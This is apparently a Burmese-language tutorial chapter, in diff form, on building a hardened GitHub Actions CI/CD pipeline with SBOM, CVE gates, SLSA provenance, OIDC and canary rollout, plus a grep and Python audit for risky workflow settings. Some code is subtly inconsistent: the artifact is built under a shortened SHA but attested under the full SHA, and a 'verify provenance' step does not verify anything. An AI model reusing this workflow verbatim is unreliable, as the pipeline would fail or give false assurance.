@@ -1,0 +1,550 @@
+## Deployment Pipeline ၏ အခန်းကဏ္ဍ — အစအဆုံး လုံခြုံခိုင်မာသော CI/CD ဗိသုကာ
+
+ခေတ်မီ လေကြောင်းလိုင်းတစ်ခု၏ ဘေးကင်းရေးစနစ်ကို တွေးကြည့်ပါ။ လက်မှတ်စစ်ဆေးသည့် ကောင်တာ၊ ခရီးဆောင်အိတ် X-ray စက်၊ လေယာဉ်အင်ဂျင် စစ်ဆေးသည့် အင်ဂျင်နီယာအဖွဲ့၊ လောင်စာဆီဖြည့်သည့် အဖွဲ့နှင့် လေယာဉ်ပြေးလမ်း ထိန်းချုပ်ရေးမျှော်စင် (Control Tower) တို့သည် တစ်ခုနှင့်တစ်ခု မချိတ်ဆက်ဘဲ စက္ကူစာရွက်ကိုယ်စီဖြင့် သီးခြားလုပ်နေကြသည်ဟု မြင်ယောင်ကြည့်ပါ။ အကယ်၍ မန်နေဂျာတစ်ဦးက "အရေးကြီးလို့ ဒီခရီးသည်ကို X-ray မဖြတ်ဘဲ လေယာဉ်ပေါ် တိုက်ရိုက်တက်ခွင့်ပေးလိုက်" ဟု ဖြတ်လမ်းသုံးလိုက်လျှင် ကျန်အဖွဲ့များက မည်မျှပင် ကြိုးစားစစ်ဆေးထားစေကာမူ စနစ်တစ်ခုလုံး၏ လုံခြုံရေး ချက်ချင်းကျိုးပေါက်သွားမည် ဖြစ်သည်။
+
+Software Engineering တွင်လည်း ထိုနည်းအတိုင်းပင် ဖြစ်သည်။ အဖွဲ့အစည်းများစွာသည် Continuous Delivery ကို "deploy လုပ်ပေးသည့် bash script တစ်ခု" သို့မဟုတ် "CI tool တစ်ခု ထည့်ထားခြင်း" ဟုသာ အပေါ်ယံမြင်တတ်ကြသည်။ Dave Farley က *Continuous Delivery Pipelines* ၏ နောက်ဆုံးအခန်း (Chapter 20 နှင့် Appendix A) တွင် အလေးထားသတိပေးထားသကဲ့သို့ **Deployment Pipeline သည် build script ၏ နောက်ထပ်နာမည်တစ်ခု မဟုတ်ပါ**။ ၎င်းသည် စိတ်ကူးတစ်ခု (**Idea**) မှ စတင်ပြီး အသုံးပြုသူလက်ထဲသို့ တန်ဖိုးရှိပြီး လုံခြုံစိတ်ချရသော software (**Valuable Software in the Hands of Users**) ရောက်ရှိသွားသည်အထိ အဖွဲ့အစည်းတစ်ခုလုံး၏ အလုပ်လုပ်ပုံကို စနစ်တကျ ချိတ်ဆက်ပေးသော **Organizing Mechanism** — တစ်နည်းအားဖြင့် အဖွဲ့အစည်း၏ **Nervous System (အာရုံကြောစနစ်)** ဖြစ်သည်။
+
+ဤ Capstone အခန်း (`CI.20`) တွင် `CI.1` မှ `CI.19` အထိ သင်ယူခဲ့သော မူဝါဒများ၊ လုံခြုံရေးကာကွယ်ချက်များနှင့် လက်တွေ့ကိရိယာများအားလုံးကို **End-to-End Hardened CI/CD Reference Architecture** တစ်ခုတည်းအဖြစ် ပေါင်းစည်းတည်ဆောက်မည်ဖြစ်သည်။ အခန်းပြီးဆုံးချိန်တွင် သင်သည် GitHub Actions၊ SLSA 1.2 Provenance၊ OIDC Keyless Federation၊ SBOM/CVE Fail-Closed Gates၊ Expand-and-Contract Database Migrations၊ Progressive Canary Rollback နှင့် DORA Telemetry တို့ကို ချိတ်ဆက်ထားသော production-grade pipeline တစ်ခုလုံးကို ကိုယ်တိုင်ဒီဇိုင်းဆွဲနိုင်ပြီး လုံခြုံရေးကွက်လပ် (bypass gaps) များကို ရှာဖွေစစ်ဆေးပြင်ဆင်နိုင်မည် ဖြစ်သည်။
+
+---
+
+### 1. Idea-to-User Flow နှင့် Forcing-Function: Build Script ထက် ကျော်လွန်သော Pipeline
+
+အဘယ်ကြောင့် Deployment Pipeline ကို engineering discipline တစ်ခုလုံး၏ ဗဟိုချက်အဖြစ် သတ်မှတ်ရသနည်း။ စက်ရုံတစ်ခုတွင် ကုန်ပစ္စည်းထုတ်လုပ်သည့် conveyor belt ကို မြင်ယောင်ကြည့်ပါ။ အကယ်၍ ကုန်ကြမ်းစစ်ဆေးမှု နှေးနေလျှင်၊ စက်တစ်လုံး ခဏခဏပျက်နေလျှင် သို့မဟုတ် ထုပ်ပိုးမှုအဆင့်တွင် အမှားများနေလျှင် conveyor belt ပေါ်တွင် ချက်ချင်းမြင်သာလာသည်။ ထိုနည်းတူ Deployment Pipeline သည် software delivery လမ်းကြောင်းတစ်လျှောက် ဖုံးကွယ်နေတတ်သော ပြဿနာအားလုံးကို မျက်နှာပြင်ပေါ်သို့ ဆွဲတင်ပေးသည်။
+
+Dave Farley ၏ အဓိကမူမှာ အလွန်ရှင်းလင်းသည်။ ကျွန်ုပ်တို့သည် Idea မှ User ထံသို့ ရောက်ရှိသည့် လုပ်ငန်းစဉ်ကို အကောင်းဆုံးဖြစ်အောင် optimize လုပ်နေခြင်းဖြစ်ပြီး အောင်မြင်မှုကို **Feedback ၏ မြန်နှုန်း (Speed)** နှင့် **အရည်အသွေး (Quality)** ဖြင့် တိုင်းတာသည်။ မြန်ဆန်ပြီး အရည်အသွေးမြင့်သော feedback ကို ရရှိအောင် ဦးတည်ကြိုးစားခြင်းသည် <TermTooltip term="Forcing-Function" meaning="ပိုမိုကောင်းမွန်သော ဗိသုကာ၊ စမ်းသပ်မှု၊ လုံခြုံရေးနှင့် အဖွဲ့အစည်းပုံစံများကို မလွဲမသွေ ပြောင်းလဲကျင့်သုံးလာစေရန် တွန်းအားပေးသည့် စနစ်ဆိုင်ရာ စည်းကမ်းချက်">forcing-function</TermTooltip> တစ်ခုအဖြစ် လုပ်ဆောင်သည်။
+
+အဘယ်ကြောင့် Fast Feedback သည် ယဉ်ကျေးမှုနှင့် ဗိသုကာတစ်ခုလုံးကို ပြောင်းလဲပေးနိုင်သနည်း။ အဖွဲ့တစ်ဖွဲ့သည် commit လုပ်ပြီး ၅ မိနစ်အတွင်း စိတ်ချရသော pass/fail အဖြေရရမည်ဟု တင်းကျပ်စွာ သတ်မှတ်လိုက်သည်နှင့် ယခင်က မျက်ကွယ်ပြုထားခဲ့သော နည်းပညာအကြွေး (Technical Debt) အားလုံးကို ချက်ချင်းပြင်ဆင်လာရသည်။ Test တစ်ခုက database ကို ခေါ်နေ၍ ၁၂ မိနစ်ကြာနေလျှင် test double နှင့် Dependency Inversion ကို ပြောင်းရေးလာရသည်။ Build server တွင် dependency များ မတူညီ၍ flaky ဖြစ်နေလျှင် hermetic lockfile builds (`npm ci`) နှင့် ephemeral containers များကို ပြောင်းသုံးလာရသည်။ Manual security review ကြောင့် release တစ်ခု ၂ ပတ်ကြာနေလျှင် SAST, SCA, SBOM, SLSA နှင့် Policy-as-Code များကို pipeline ထဲသို့ automate ထည့်သွင်းလာရသည်။ ထို့ကြောင့် Deployment Pipeline သည် အလိုအလျောက် deploy လုပ်ပေးသည့် စက်ယန္တရားသက်သက်မဟုတ်ဘဲ အဖွဲ့အစည်းတစ်ခုလုံးကို **continuous flow of ideas** ရရှိအောင် မောင်းနှင်ပေးသည့် ဗဟိုအာရုံကြောစနစ် ဖြစ်လာသည်။
+
+ဤ forcing-function မည်သို့အလုပ်လုပ်ကြောင်း `CI.1`–`CI.19` တစ်လျှောက် ပြန်လည်ဆက်စပ်ကြည့်ပါ။
+
+- **Commit Stage ကို ၅ မိနစ်အောက် ထားလိုလျှင် (`CI.8`)** — tightly coupled monolith code များကို decoupling လုပ်ရပြီး Dependency Inversion ဖြင့် testability မြင့်အောင် ရေးလာရသည် (`CI.4`, `CI.19`)။
+- **Zero-downtime ဖြင့် နေ့စဉ် အကြိမ်များစွာ release လုပ်လိုလျှင် (`CI.1`, `CI.15`)** — destructive `DROP COLUMN` များ မလုပ်ဘဲ backward-compatible Expand-and-Contract DB migrations များ ရေးလာရသည် (`CI.14`)။
+- **Log4Shell ကဲ့သို့ Critical CVE တစ်ခုကို နာရီပိုင်းအတွင်း လုံခြုံစွာ patch လုပ်လိုလျှင် (`CI.1`, `CI.9`, `CI.13`)** — long-lived GitFlow branches များကို စွန့်လွှတ်ပြီး Trunk-Based Development (`CI.6`)၊ lockfile-strict deterministic builds (`CI.5`)၊ automated SAST/SCA/SBOM/SLSA gates (`CI.8`, `CI.9`, `CI.17`) နှင့် keyless Canary rollout (`CI.15`) တို့ကို မဖြစ်မနေ တည်ဆောက်လာရသည်။
+- **Manual CAB အစည်းအဝေးများကြောင့် ရက်သတ္တပတ်ပေါင်းများစွာ မကြန့်ကြာစေလိုလျှင် (`CI.17`, `CI.18`)** — pipeline ကိုယ်တိုင်က commit SHA၊ signed review၊ CVE scan၊ SLSA provenance နှင့် deployment audit trail ကို အလိုအလျောက် ထုတ်ပေးသည့် Continuous Compliance စနစ် ဖြစ်လာရသည်။
+
+အဖွဲ့အစည်းတစ်ခုတွင် point tools များစွာ (ဥပမာ — သီးခြား SAST dashboard၊ သီးခြား manual QA spreadsheet၊ laptop ပေါ်မှ run သော Terraform script၊ production server ပေါ်သို့ SSH ဝင်ပြင်သည့် hotfix) ကို ချိတ်ဆက်မှုမရှိဘဲ ပြန့်ကျဲစွာ သုံးထားလျှင် **Fragmented Pipeline** ဖြစ်လာသည်။ Fragmented pipeline ၏ အကြီးဆုံးအန္တရာယ်မှာ **Bypass Gaps (ဖြတ်လမ်းကွက်လပ်များ)** ဖြစ်သည်။ တိုက်ခိုက်သူတစ်ဦး သို့မဟုတ် အလျင်လိုနေသော developer တစ်ဦးက <TermTooltip term="Single Path to Production" meaning="Production သို့ ရောက်ရှိမည့် code၊ config၊ database schema နှင့် infrastructure ပြောင်းလဲမှုတိုင်းသည် စစ်ဆေးအတည်ပြုထားသော Deployment Pipeline တစ်ခုတည်းကိုသာ မဖြစ်မနေ ဖြတ်သန်းရမည့် မူဝါဒ">Single Path to Production</TermTooltip> ကို ကျော်ဖြတ်နိုင်သမျှ ကာလပတ်လုံး ကျန်လုံခြုံရေးကိရိယာအားလုံး အချည်းနှီးဖြစ်သွားနိုင်သည်။
+
+အောက်ပါဇယားသည် `CI.1` မှ `CI.19` အထိ အခန်းတိုင်း၏ အခန်းကဏ္ဍကို Unified Hardened Pipeline အလွှာ ၅ လွှာအတွင်း မည်သို့ပေါင်းစည်းထားကြောင်း အကျဉ်းချုပ် ဖော်ပြထားသည်။
+
+| Unified Layer | ပါဝင်သော အခန်းများ | အဓိက Engineering & Security Control | ပိတ်ဆို့သော ခြိမ်းခြောက်မှု (Threat Mitigated) |
+|---|---|---|---|
+| **1. Source & Dev Foundation** | `CI.1`, `CI.3`, `CI.4`, `CI.5`, `CI.6`, `CI.7` | Trunk-based dev, signed commits, Repository Rulesets, `CODEOWNERS`, `npm ci`, deterministic TDD, zero prod creds on laptops | Force-push sabotage, unreviewed pipeline edits, secret leaks, local-vs-CI drift |
+| **2. Fast Commit & Supply Chain** | `CI.2`, `CI.8`, `CI.9` | `<5 min` parallel commit stage, ephemeral hermetic runners, Build-Once `@sha256:` artifact, Syft SBOM, Trivy fail-closed CVE gate, SLSA 1.2 Provenance | Mutable tag overwrite (TOCTOU), dependency confusion, unpatched CRITICAL CVEs, polluted build cache |
+| **3. Ephemeral Verification & NFR** | `CI.10`, `CI.11`, `CI.12`, `CI.13`, `CI.14` | Ephemeral acceptance envs, 4-layer executable specs, non-blocking exploratory previews, p95/p99 latency budgets, DAST/IaC fail-closed gates, Expand-and-Contract SQL + PII scrubbing | Shared dirty staging drift, silent fail-open scanners, prod PII leakage, destructive schema rollback crashes |
+| **4. Keyless Delivery & Compliance** | `CI.15`, `CI.16`, `CI.17` | Scoped OIDC (`id-token: write`), protected Environments (`prevent_self_review`), IaC ephemeral runners, Blue/Green & Canary 5%→25%→100% + auto-rollback, OPA/SLSA L3 evidence | Static cloud key theft, single-person prod fraud, persistent self-hosted runner compromise, big-bang outages |
+| **5. Feedback & Organizational Loop** | `CI.18`, `CI.19`, `CI.20` | DORA Four Keys (DF, Lead Time, CFR, MTTR) + CVE MTTR, deterministic high-stakes replay tests, unified zero-bypass scorecard | Goodhart's Law vanity metrics, hidden bottlenecks, non-deterministic race conditions, fragmented bypass gaps |
+
+လက်တွေ့တွင် မိမိ repository ၌ Single Path to Production မူဝါဒကို ချိုးဖောက်နိုင်သော ဖြတ်လမ်းများ ရှိမရှိ စတင်စစ်ဆေးလိုလျှင် Git history နှင့် workflow ဖိုင်များကို အောက်ပါကဲ့သို့ စစ်ဆေးနိုင်သည်။
+
+```bash
+# Repository အတွင်း commit signature status နှင့် pipeline file ပြောင်းလဲမှုများကို စစ်ဆေးခြင်း
+git log -n 5 --show-signature --oneline -- .github/workflows/
+
+# Workflow YAML များအတွင်း dangerously broad permissions သို့မဟုတ် fail-open bypass များ ရှိမရှိ scan လုပ်ခြင်း
+grep -rnE "write-all|pull_request_target|continue-on-error:\s*true|\|\|\s*true" .github/workflows/ || echo "PASS: No obvious bypass patterns found"
+```
+
+Flag ရှင်းလင်းချက် — `git log --show-signature -- .github/workflows/` သည် pipeline-as-code ဖိုင်များကို ပြင်ဆင်ခဲ့သည့် commit တိုင်း cryptographic signature ပါမပါ စစ်ဆေးသည်။ `grep -rnE` တွင် `-r` သည် recursive scan၊ `-n` သည် line number ပြသခြင်း၊ `-E` သည် extended regex ဖြစ်ပြီး မည်သည့် dangerous pattern မျှ မတွေ့မှ `PASS` ထုတ်ပေးသည်။ မျှော်မှန်း output မှာ အောက်ပါအတိုင်း ဖြစ်သည်။
+
+```text
+PASS: No obvious bypass patterns found
+```
+
+---
+
+### 2. End-to-End Hardened Reference Architecture: GitHub Actions + SLSA 1.2 + OIDC
+
+လုံခြုံခိုင်မာသော Deployment Pipeline တစ်ခုကို လေဆိပ်၏ အဆင့်ဆင့် စစ်ဆေးရေးဂိတ်များကဲ့သို့ တည်ဆောက်ရသည်။ ဂိတ်တစ်ခုချင်းစီသည် မိမိအလုပ်အတွက် အနည်းဆုံးလိုအပ်သော လုပ်ပိုင်ခွင့် (**Least Privilege**) ကိုသာ ကိုင်ဆောင်ထားရပြီး ရှေ့ဂိတ်မအောင်မြင်ဘဲ နောက်ဂိတ်သို့ လုံးဝကျော်တက်ခွင့် မရှိရပါ။
+
+GitHub Actions ကို အသုံးပြု၍ `CI.1`–`CI.19` တစ်လျှောက်ရှိ hardening rules အားလုံးကို ပေါင်းစည်းထားသော **Production Reference Workflow (`.github/workflows/release-pipeline.yml`)** ၏ ဗိသုကာအပြည့်အစုံကို လေ့လာကြည့်ပါ။
+
+```yaml
+name: hardened-release-pipeline
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+    branches: [main]
+
+# 1. Default-Deny Token Permissions (CI.3, CI.20)
+permissions: {}
+
+# 2. Newest-RC Discipline without interrupting live prod deploys (CI.3, CI.19)
+concurrency:
+  group: release-${{ github.ref }}
+  cancel-in-progress: false
+
+jobs:
+  commit-gate:
+    name: "Stage 1: Fast Commit Gate (<5 min)"
+    runs-on: ubuntu-24.04
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+        with:
+          persist-credentials: false
+      - name: Safe PR metadata audit (env indirection prevents script injection)
+        env:
+          PR_TITLE: ${{ github.event.pull_request.title }}
+        run: |
+          set -euo pipefail
+          printf 'Validating change: %s\n' "${PR_TITLE:-main-branch-push}"
+      - name: Deterministic install, unit tests, SAST & secret scan
+        run: |
+          set -euo pipefail
+          npm ci --ignore-scripts
+          npm run typecheck
+          npm test
+          npm audit --audit-level=high
+
+  build-and-attest:
+    name: "Stage 2: Build-Once, SBOM, CVE Gate & SLSA 1.2 Provenance"
+    needs: commit-gate
+    if: github.event_name == 'push' && github.ref == 'refs/heads/main'
+    runs-on: ubuntu-24.04
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+      attestations: write
+    outputs:
+      artifact_digest: ${{ steps.digest.outputs.sha256 }}
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+        with:
+          persist-credentials: false
+      - name: Build immutable release candidate & capture SHA-256 digest
+        id: digest
+        run: |
+          set -euo pipefail
+          mkdir -p dist
+          tar -czf dist/app-${GITHUB_SHA::12}.tar.gz src/ package-lock.json
+          DIGEST=$(sha256sum dist/app-${GITHUB_SHA::12}.tar.gz | awk '{print $1}')
+          echo "sha256=${DIGEST}" >> "$GITHUB_OUTPUT"
+      - name: Generate CycloneDX SBOM & Fail-Closed CVE Gate
+        run: |
+          set -euo pipefail
+          syft dir:. -o cyclonedx-json=dist/sbom.cdx.json
+          trivy sbom dist/sbom.cdx.json --severity HIGH,CRITICAL --exit-code 1
+      - name: Attest SLSA 1.2 Build Provenance
+        uses: actions/attest-build-provenance@c074443f1aee8d4aeeae555aebba3282517141b2 # v2.2.3
+        with:
+          subject-path: dist/app-${{ github.sha }}.tar.gz
+
+  acceptance-and-nfr:
+    name: "Stage 3: Ephemeral Acceptance, Expand-Only DB & p99 Perf Gate"
+    needs: build-and-attest
+    runs-on: ubuntu-24.04
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+        with:
+          persist-credentials: false
+      - name: Verify expand-only migrations & ephemeral acceptance + p99 budget
+        env:
+          ARTIFACT_DIGEST: ${{ needs.build-and-attest.outputs.artifact_digest }}
+        run: |
+          set -euo pipefail
+          printf 'Testing immutable artifact sha256:%s in ephemeral stack\n' "$ARTIFACT_DIGEST"
+          ./scripts/verify-expand-migrations.sh migrations/
+          ./scripts/run-acceptance-and-p99-gate.sh
+
+  deploy-canary-prod:
+    name: "Stage 4: Keyless OIDC Canary (5%->25%->100%) & Auto-Rollback"
+    needs: acceptance-and-nfr
+    runs-on: ubuntu-24.04
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - uses: aws-actions/configure-aws-credentials@e3dd6a429d7300a6a4c196c26e071d42e0343502 # v4.0.2
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/acme-prod-oidc-deploy
+          aws-region: ap-southeast-1
+      - name: Verify SLSA provenance & run progressive canary with rollback circuit breaker
+        env:
+          ARTIFACT_DIGEST: ${{ needs.build-and-attest.outputs.artifact_digest }}
+        run: |
+          set -euo pipefail
+          ./scripts/deploy-canary-with-rollback.sh "registry.internal/app@sha256:${ARTIFACT_DIGEST}"
+
+  dora-telemetry:
+    name: "Stage 5: Emit DORA & Continuous Compliance Evidence"
+    needs: [build-and-attest, deploy-canary-prod]
+    if: always() && needs.build-and-attest.result == 'success'
+    runs-on: ubuntu-24.04
+    permissions:
+      contents: read
+    steps:
+      - name: Record immutable DORA deployment & compliance event
+        env:
+          DEPLOY_RESULT: ${{ needs.deploy-canary-prod.result }}
+          ARTIFACT_DIGEST: ${{ needs.build-and-attest.outputs.artifact_digest }}
+        run: |
+          set -euo pipefail
+          printf '{"sha":"%s","digest":"%s","deploy_result":"%s"}\n' \
+            "$GITHUB_SHA" "$ARTIFACT_DIGEST" "$DEPLOY_RESULT"
+```
+
+ဤ reference architecture ထဲရှိ အရေးကြီးသော ဒီဇိုင်းဆုံးဖြတ်ချက် ၆ ချက်ကို သေချာမှတ်သားပါ။
+
+1. **Top-Level `permissions: {}`**: Workflow တစ်ခုလုံးကို default-deny ဖြင့် စတင်ပြီး job တစ်ခုချင်းစီက မိမိတကယ်လိုအပ်သော scope (`contents: read`, `id-token: write`, `attestations: write`) ကိုသာ ခွဲယူသည်။ `commit-gate` သည် PR code ကို run ရသော်လည်း `id-token: write` သို့မဟုတ် `packages: write` လုံးဝမရရှိပါ။
+2. **`persist-credentials: false`**: `actions/checkout` ပြီးနောက် `.git/config` ထဲတွင် `GITHUB_TOKEN` ကျန်မနေစေရန် ပိတ်ထားပြီး build scripts များက token ခိုးယူနိုင်ခြေကို ဖြတ်တောက်သည်။
+3. **Full 40-Character Commit SHA Pinning**: `actions/checkout@v4` ကဲ့သို့ mutable tag များအစား 40-char immutable SHA ကို pin လုပ်ပြီး human readability အတွက် comment (`# v4.2.2`) တွဲရေးသည်။
+4. **Safe `env:` Indirection**: `${{ github.event.pull_request.title }}` ကဲ့သို့ untrusted user input ကို `run:` shell string ထဲ တိုက်ရိုက်မထည့်ဘဲ `env:` မှတစ်ဆင့် double-quoted variable (`"$PR_TITLE"`) အဖြစ်သာ ဖတ်သည်။
+5. **Digest Passing Across Jobs**: `build-and-attest` တွင် တစ်ကြိမ်တည်း တည်ဆောက်ထားသော artifact ၏ SHA-256 digest ကို `outputs.artifact_digest` ဖြင့် `acceptance-and-nfr` နှင့် `deploy-canary-prod` ထံ လက်ဆင့်ကမ်းသည်။ မည်သည့် stage တွင်မျှ ပြန် rebuild မလုပ်ပါ။ ဤနည်းဖြင့် Acceptance stage တွင် စမ်းသပ်အောင်မြင်ခဲ့သော exact binary bytes များသည် Production server ပေါ်တွင် run မည့် exact bytes များနှင့် တစ်ထပ်တည်းတူညီကြောင်း သင်္ချာနည်းအရ အာမခံနိုင်သည်။
+6. **`if: always()` on Telemetry Stage**: Deploy အောင်မြင်သည်ဖြစ်စေ၊ rollback ဖြစ်သွားသည်ဖြစ်စေ DORA telemetry မှတ်တမ်းကျန်ရှိနေစေရန် `dora-telemetry` stage က မှတ်တမ်းတင်သည်။ အောင်မြင်သော deploy များကိုသာ မှတ်တမ်းတင်ပြီး ကျရှုံးသော deploy များကို ချန်လှပ်ထားမိပါက Change Failure Rate (CFR) သည် အမြဲ 0% ဟု အတုအယောင်ပြနေပြီး အဖွဲ့အတွက် အန္တရာယ်ရှိသော blind spot ဖြစ်သွားမည်။
+7. **Concurrency Separation Between PR & Production**: PR validation jobs များတွင် commit အသစ်တက်လာလျှင် အဟောင်းကို cancel လုပ်ခြင်း (`cancel-in-progress: true`) သည် runner resource ချွေတာပြီး newest-RC feedback ကို မြန်ဆန်စေသည်။ သို့သော် `deploy-canary-prod` ကဲ့သို့ live production infrastructure ကို ပြောင်းလဲနေသည့် job တွင်မူ `cancel-in-progress: false` ထားရှိရမည် — သို့မှသာ တစ်ဝက်တစ်ပျက် deploy ဖြတ်ချခံရပြီး half-migrated state မဖြစ်ပေါ်စေရန် ကာကွယ်နိုင်မည်။
+
+ဤ workflow invariants များ ကိုက်ညီမှုရှိမရှိ မိမိစက်ပေါ်တွင် local policy checker ဖြင့် ချက်ချင်းစမ်းသပ်နိုင်သည်။
+
+```bash
+# Local workflow policy audit script ဖြင့် security invariants ၉ ချက် စစ်ဆေးခြင်း
+python3 - <<'PY'
+import re, pathlib, sys
+
+wf_path = pathlib.Path(".github/workflows/release-pipeline.yml")
+if not wf_path.exists():
+    print("INFO: Run inside a repo with .github/workflows/release-pipeline.yml")
+    sys.exit(0)
+
+wf = wf_path.read_text()
+checks = {
+    "default_deny_permissions": bool(re.search(r"^permissions:\s*\{\}", wf, re.M)),
+    "no_write_all": "write-all" not in wf,
+    "no_pr_target": "pull_request_target" not in wf,
+    "concurrency_set": "concurrency:" in wf and "cancel-in-progress: false" in wf,
+    "oidc_id_token": "id-token: write" in wf,
+    "attestations_write": "attestations: write" in wf,
+    "prod_environment": "environment: production" in wf,
+    "sha_pinned_actions": all(re.search(r"@[0-9a-f]{40}\b", l) for l in wf.splitlines() if "uses:" in l),
+    "no_inline_untrusted_expr": not any("run:" in l and "${{ github.event." in l for l in wf.splitlines()),
+}
+for name, ok in checks.items():
+    print(f"[{'PASS' if ok else 'FAIL'}] {name}")
+sys.exit(0 if all(checks.values()) else 1)
+PY
+```
+
+စံကိုက် workflow ဖိုင်တစ်ခုပေါ်တွင် ဤစစ်ဆေးမှုကို run ပါက အောက်ပါ output ထွက်ပေါ်လာမည်ဖြစ်သည်။
+
+```text
+[PASS] default_deny_permissions
+[PASS] no_write_all
+[PASS] no_pr_target
+[PASS] concurrency_set
+[PASS] oidc_id_token
+[PASS] attestations_write
+[PASS] prod_environment
+[PASS] sha_pinned_actions
+[PASS] no_inline_untrusted_expr
+```
+
+---
+
+### 3. Build-Once Supply-Chain Chain of Custody: SBOM, CVE Gate နှင့် SLSA 1.2 Provenance
+
+ဆေးဝါးထုတ်လုပ်သည့် စက်ရုံတစ်ခုကို စဉ်းစားကြည့်ပါ။ ဆေးပုလင်းတစ်လုံးသည် ဆေးရုံသို့ မရောက်မီ အချက် ၃ ချက် ပါရှိရသည် — (၁) အထဲတွင် ပါဝင်သော ဓာတုပစ္စည်းအတိအကျစာရင်း (**Ingredients Manifest / SBOM**), (၂) အဆိပ်အတောက်ကင်းကြောင်း ဓာတ်ခွဲစစ်ဆေးချက် (**Quality/CVE Test**), နှင့် (၃) မည်သည့်အသိအမှတ်ပြုစက်ရုံက မည်သည့်ကုန်ကြမ်းဖြင့် ထုတ်လုပ်ပြီး ချိတ်ပိတ်ထားကြောင်း မပြင်ဆင်နိုင်သော တံဆိပ် (**Tamper-Evident Factory Seal / SLSA Provenance**) တို့ဖြစ်သည်။ အကယ်၍ ဆေးပုလင်းပေါ်တွင် လက်ရေးဖြင့်ကပ်ထားသော စတစ်ကာ (`:latest`) ကိုသာ ယုံကြည်လိုက်လျှင် လမ်းတစ်ဝက်တွင် ဆေးပုလင်းအတုဖြင့် လဲလှယ်ခံရနိုင်သည်။
+
+Software supply chain တွင်လည်း Build-Once Artifact (`CI.2`, `CI.8`) ကို commit မှ production အထိ မပြတ်တောက်သော **Chain of Custody (ခြေရာခံထိန်းသိမ်းမှုကွင်းဆက်)** ဖြင့် ချည်နှောင်ထားရသည်။ ခေတ်မီ 2026 စံနှုန်းတွင် **OpenSSF SLSA 1.2** (<TermTooltip term="SLSA 1.2 Provenance" meaning="OpenSSF Supply-chain Levels for Software Artifacts v1.2 စံနှုန်းဖြစ်ပြီး Build Track (တည်ဆောက်မှုသက်သေ) နှင့် Source Track (source code သမာဓိ) နှစ်မျိုးလုံးကို cryptographically အတည်ပြုပေးသော framework">SLSA 1.2 Provenance</TermTooltip>) ကို အသုံးပြုသည်။ ရှေးဟောင်း SLSA 0.1/1.0 နှင့်မတူဘဲ SLSA 1.2 သည် **Build Track** (isolated hermetic builder တွင် မည်သည့် source + workflow ဖြင့် build လုပ်ခဲ့ကြောင်း falsifiable provenance) သာမက **Source Track** (branch protection, two-person review, revision history integrity) ကိုပါ ခွဲခြားတိုင်းတာပေးသည်။
+
+Supply-Chain Chain of Custody ၏ မဖြစ်မနေ အစိတ်အပိုင်း ၄ ခုမှာ —
+
+1. **Cryptographic Digest Pinning (`@sha256:`)**: Artifact သို့မဟုတ် container image ကို mutable tag (`:v2.4`, `:latest`) ဖြင့် promote မလုပ်ဘဲ 64-hex SHA-256 content digest ဖြင့်သာ stage တစ်ခုမှ နောက်တစ်ခုသို့ ပို့ဆောင်သည်။ ထိုသို့လုပ်ခြင်းဖြင့် <TermTooltip term="TOCTOU (Time-of-Check to Time-of-Use)" meaning="စစ်ဆေးသည့်အချိန် (Time-of-Check) နှင့် အမှန်တကယ် deploy/အသုံးပြုသည့်အချိန် (Time-of-Use) ကြားတွင် mutable tag သို့မဟုတ် file ကို လဲလှယ်တိုက်ခိုက်ခံရသော အားနည်းချက်">TOCTOU</TermTooltip> တိုက်ခိုက်မှုကို အမြစ်ပြတ်ပိတ်ဆို့သည်။
+2. **SBOM Generation (`syft` — CycloneDX / SPDX)**: Build ပြီးတိုင်း artifact ထဲတွင် ပါဝင်သော OS packages နှင့် language libraries အားလုံးကို machine-readable SBOM အဖြစ် တွဲထုတ်ထားသည်။ နောက်နေ့တွင် Zero-Day CVE အသစ်ပေါ်လာပါက production တွင် မည်သည့် service များ ထိခိုက်နေသည်ကို စက္ကန့်ပိုင်းအတွင်း ပြန်ရှာနိုင်သည်။
+3. **Fail-Closed CVE Gate (`trivy --exit-code 1`)**: `HIGH` သို့မဟုတ် `CRITICAL` vulnerability တွေ့ရှိပါက <TermTooltip term="Fail-Closed Gate" meaning="စစ်ဆေးမှု မအောင်မြင်ခြင်း သို့မဟုတ် စစ်ဆေးသည့်ကိရိယာ ချို့ယွင်းခြင်း ဖြစ်ပေါ်ပါက ရှေ့ဆက်ခွင့် လုံးဝပိတ်ပင်ပြီး non-zero exit code ဖြင့် ရပ်တန့်ပေးသော လုံခြုံရေးဂိတ်">Fail-Closed Gate</TermTooltip> အဖြစ် non-zero exit code ဖြင့် pipeline ကို ချက်ချင်းရပ်တန့်စေသည်။ Risk acceptance လိုအပ်ပါက `|| true` ဖြင့် မကျော်ဘဲ သက်တမ်းကန့်သတ်ချက်ပါသော OpenVEX / policy exception ဖြင့်သာ auditable ဖြစ်အောင် စီမံသည်။
+4. **Signed in-toto SLSA 1.2 Provenance (`actions/attest-build-provenance` / `cosign`)**: Deploy stage သို့မဟုတ် Kubernetes Admission Controller သည် artifact ကို လက်မခံမီ ၎င်း၏ SHA-256 digest သည် trusted hosted CI builder (`https://github.com/actions/runner/github-hosted`) မှ ထုတ်ပေးထားသော SLSA v1 provenance statement နှင့် အတိအကျ ကိုက်ညီမှု ရှိမရှိ cryptographically စစ်ဆေးသည်။
+
